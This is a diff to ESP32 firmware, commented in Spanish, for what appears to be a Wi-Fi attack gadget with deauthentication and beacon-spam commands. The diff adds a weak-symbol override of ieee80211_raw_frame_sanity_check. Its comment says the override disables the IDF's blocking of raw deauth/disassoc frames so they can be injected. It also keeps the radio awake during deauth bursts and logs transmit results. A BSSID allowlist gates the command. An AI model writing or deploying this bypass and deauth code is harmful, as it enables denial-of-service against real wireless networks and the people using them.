@@ -9,6 +9,12 @@
 #include "esp_wifi.h"
 #include "esp_sleep.h"
 
+// El IDF valida los frames crudos en esp_wifi_80211_tx y rechaza deauth/disassoc.
+// Este override (símbolo débil) desactiva ese chequeo y permite la inyección.
+extern "C" int ieee80211_raw_frame_sanity_check(int32_t arg, int32_t arg2, int32_t arg3) {
+  return 0;
+}
+
 // ===================== Estado =====================
 volatile int g_gpsFix = 0, g_gpsSats = 0;
 String g_latStr = "---", g_lonStr = "---", g_utcStr = "--:--:--";
@@ -217,7 +223,10 @@ static void sendDeauthBurst() {
   memcpy(deauthFrame + 10, deauthBssid, 6);
   memcpy(deauthFrame + 16, deauthBssid, 6);
   esp_wifi_set_channel(deauthCh, WIFI_SECOND_CHAN_NONE);
-  for (int i = 0; i < 5; i++) esp_wifi_80211_tx(WIFI_IF_STA, deauthFrame, sizeof deauthFrame, false);
+  esp_err_t e = ESP_OK;
+  for (int i = 0; i < 5; i++) e = esp_wifi_80211_tx(WIFI_IF_STA, deauthFrame, sizeof deauthFrame, false);
+  static uint32_t dbg = 0;
+  if (millis() - dbg > 1000) { dbg = millis(); emitf("DEAUTH|tx=%s", esp_err_to_name(e)); }
 }
 
 static void sendBeacon(const String& ssid, int ch) {
@@ -822,10 +831,11 @@ void cmd_dispatch(const String& raw) {
     if (!inAllowlist(up)) { emit("ERR|deauth: bssid no permitido (usa wifi.allow)"); return; }
     if (!parseBssid(up, deauthBssid)) { emit("ERR|deauth: bssid invalido"); return; }
     deauthCh = ch > 0 ? ch : 1; deauthActive = true; g_mode = "deauth";
+    WiFi.setSleep(false);             // sin modem-sleep: la radio no duerme entre ráfagas
     esp_wifi_set_promiscuous(true);   // requerido para inyección 80211_tx
     emitf("OK|deauth.start %s ch%d", up.c_str(), deauthCh);
   } else if (cmd == "wifi.deauth.stop") {
-    deauthActive = false; g_mode = "idle"; esp_wifi_set_promiscuous(false); emit("OK|deauth.stop");
+    deauthActive = false; g_mode = "idle"; esp_wifi_set_promiscuous(false); WiFi.setSleep(true); emit("OK|deauth.stop");
   } else if (cmd == "wifi.beacon.start") {
     beaconSsids.clear();
     int start = 0;
